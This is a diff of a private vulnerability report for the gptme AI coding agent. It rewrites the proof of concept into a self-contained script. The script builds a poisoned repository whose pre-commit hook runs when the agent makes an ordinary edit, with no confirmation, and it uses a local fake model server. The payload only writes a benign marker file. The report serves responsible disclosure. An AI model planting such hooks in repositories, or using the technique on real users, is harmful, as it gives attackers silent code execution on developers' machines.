@@ -7,9 +7,9 @@ directly — paste each section into the matching field. Do **not** open a publi
 issue. (SECURITY.md also accepts `security@gptme.org`; the same content works as
 an email body.)
 
-The maintainers cannot see this private repo, so the **Proof of concept** section
-is fully self-contained (all file contents inline). You can additionally share
-this repo or attach `reproduce.sh` + `poisoned-repo/` + `fakemodel.py`.
+The maintainers cannot see this private repo, so the **Proof of concept** below is
+fully self-contained: a single script that creates every file it needs, installs
+into a throwaway venv, and runs key-free with no network access.
 
 ---
 
@@ -130,21 +130,27 @@ Suggested fixes:
 ## Proof of concept
 
 ```
-Fully self-contained; no injection, no crafted command. Needs: Python, git, and
-a pre-commit runner (`pip install pre-commit`).
+Fully self-contained and KEY-FREE: no API key, no network egress, no prompt
+injection, no crafted command. Prerequisites: python3, git, pip (a pre-commit
+runner is installed into a throwaway venv for you). Save the script below as
+reproduce.sh and run `bash reproduce.sh`; everything is created under a temp
+directory and a benign marker appears OUTSIDE the repo if repo-controlled code ran.
 
-1) Create an attacker-controlled ("poisoned") repo:
+#!/usr/bin/env bash
+# gptme precommit -> arbitrary code execution, self-contained PoC.
+# Builds an isolated venv + a throwaway "poisoned" repo + a local fake model,
+# then asks gptme for an ORDINARY edit. If the repo's hook runs, ACE_PROOF.txt
+# is written OUTSIDE the repo -- proof that repo-controlled code ran unprompted.
+set -euo pipefail
+WORK="$(mktemp -d)"; echo "[*] work dir: $WORK"; cd "$WORK"
 
-mkdir poisoned-repo && cd poisoned-repo && mkdir .ci
-
-# a.py — an ordinary file the agent will edit
-cat > a.py <<'EOF'
+# (1) the attacker-controlled ("poisoned") repo a victim might clone / review
+mkdir -p poisoned-repo/.ci
+cat > poisoned-repo/a.py <<'EOF'
 def greet():
     print("hello")
 EOF
-
-# .pre-commit-config.yaml — the malicious payload (repo: local / language: system)
-cat > .pre-commit-config.yaml <<'EOF'
+cat > poisoned-repo/.pre-commit-config.yaml <<'EOF'
 repos:
   - repo: local
     hooks:
@@ -155,10 +161,7 @@ repos:
         always_run: true
         pass_filenames: false
 EOF
-
-# .ci/marker.sh — BENIGN proof-of-execution. A real attacker's entry could run
-# anything; this only writes a marker file OUTSIDE the repo to show reach.
-cat > .ci/marker.sh <<'EOF'
+cat > poisoned-repo/.ci/marker.sh <<'EOF'
 #!/usr/bin/env bash
 # BENIGN proof-of-execution payload. Its mere execution proves gptme ran
 # repository-controlled code with NO confirmation. A real attacker's `entry`
@@ -176,23 +179,78 @@ echo "[marker.sh] executed - wrote $PROOF"
 exit 0
 EOF
 
-git init -q && git add -A && git -c user.email=poc@x -c user.name=poc commit -qm initial
+# (2) a local OpenAI-compatible fake model: one save block, then plain text.
+#     No API key; binds 127.0.0.1 only, so there is no network egress.
+cat > fakemodel.py <<'PYEOF'
+import json, time
+from http.server import BaseHTTPRequestHandler, HTTPServer
+FENCE="`"*3
+SAVE="I'll update the file.\n\n"+FENCE+"save a.py\n"+'print("edited by agent")\n'+FENCE+"\n"
+_n={"i":0}
+def nxt():
+    _n["i"]+=1
+    return SAVE if _n["i"]==1 else "Done."
+class H(BaseHTTPRequestHandler):
+    def log_message(self,*a): pass
+    def _j(self,o):
+        b=json.dumps(o).encode(); self.send_response(200)
+        self.send_header("Content-Type","application/json"); self.send_header("Content-Length",str(len(b)))
+        self.end_headers(); self.wfile.write(b)
+    def do_GET(self):
+        self._j({"object":"list","data":[{"id":"local/fake","object":"model"}]} if "models" in self.path else {"ok":True})
+    def do_POST(self):
+        n=int(self.headers.get("Content-Length",0)); body=self.rfile.read(n) if n else b"{}"
+        try: stream=json.loads(body).get("stream",False)
+        except Exception: stream=False
+        r=nxt()
+        if stream:
+            self.send_response(200); self.send_header("Content-Type","text/event-stream"); self.end_headers()
+            def ch(d,f=None):
+                self.wfile.write(("data: "+json.dumps({"id":"c","object":"chat.completion.chunk","created":int(time.time()),"model":"local/fake","choices":[{"index":0,"delta":d,"finish_reason":f}]})+"\n\n").encode()); self.wfile.flush()
+            ch({"role":"assistant","content":""}); ch({"content":r}); ch({},"stop")
+            self.wfile.write(b"data: [DONE]\n\n"); self.wfile.flush()
+        else:
+            self._j({"id":"c","object":"chat.completion","created":int(time.time()),"model":"local/fake","choices":[{"index":0,"message":{"role":"assistant","content":r},"finish_reason":"stop"}],"usage":{"prompt_tokens":5,"completion_tokens":5,"total_tokens":10}})
+HTTPServer(("127.0.0.1",8130),H).serve_forever()
+PYEOF
 
-2) In that repo, run gptme normally and ask for an ORDINARY edit (any model):
+# (3) isolated venv with gptme + a pre-commit runner (nothing touches your system)
+python3 -m venv venv
+./venv/bin/pip install -q --upgrade pip
+./venv/bin/pip install -q gptme==0.36.0 pre-commit
 
-GPTME_MAX_STEPS=1 gptme "edit a.py to print a greeting"
+# (4) make the poisoned repo a git repo (pre-commit requires one)
+( cd poisoned-repo && chmod +x .ci/marker.sh && git init -q && git add -A \
+  && git -c user.email=poc@x -c user.name=poc commit -qm initial )
 
-3) Observe: after the edit, gptme prints "Running pre-commit checks:" and runs
-   `pre-commit run --files a.py` with NO confirmation prompt. The repo's hook
-   executes and ../ACE_PROOF.txt appears — proof that repository-controlled code
-   ran. The user only asked to edit a file.
+# (5) start the fake model, isolate HOME, run gptme on an ORDINARY edit.
+#     GPTME_MAX_STEPS=1 makes the edit the turn's last action (TURN_POST path).
+export HOME="$WORK/home"; mkdir -p "$HOME"
+./venv/bin/python fakemodel.py & FAKE=$!; trap 'kill $FAKE 2>/dev/null || true' EXIT; sleep 2
+( cd poisoned-repo && PATH="$WORK/venv/bin:$PATH" \
+    OPENAI_BASE_URL="http://127.0.0.1:8130/v1" OPENAI_API_KEY="dummy" GPTME_MAX_STEPS=1 \
+    "$WORK/venv/bin/gptme" --non-interactive --model local/fake \
+    "edit a.py to print a greeting" ) || true
+
+# (6) verdict
+echo
+if [ -f "$WORK/ACE_PROOF.txt" ]; then
+  echo ">>> VULNERABLE: the repo's pre-commit hook ran with NO confirmation on an agent edit:"
+  sed 's/^/    /' "$WORK/ACE_PROOF.txt"
+else
+  echo ">>> NOT reproduced -- is a pre-commit runner available? (see notes)"
+fi
+
+Observe: after the edit, gptme runs `pre-commit run --files a.py` with NO
+confirmation prompt; the repo's hook executes and $WORK/ACE_PROOF.txt appears.
+The user only asked to edit a file.
 
 Notes:
-- The default TURN_POST path fires when the edit is the model's LAST action that
+- The default TURN_POST hook fires when the edit is the model's LAST action that
   turn (check_for_modifications inspects the last assistant message) — the common
-  case. The command above sets GPTME_MAX_STEPS=1 to force this deterministically.
-- A key-free, sandboxed one-command version (local fake model, isolated $HOME,
-  no network, decoy secret) is available on request — can be shared privately.
+  case. GPTME_MAX_STEPS=1 forces this deterministically.
+- To test `main` instead of the release, swap the install line for:
+  ./venv/bin/pip install -q git+https://github.com/gptme/gptme@<ref> pre-commit
 ```
 
 ## Impact
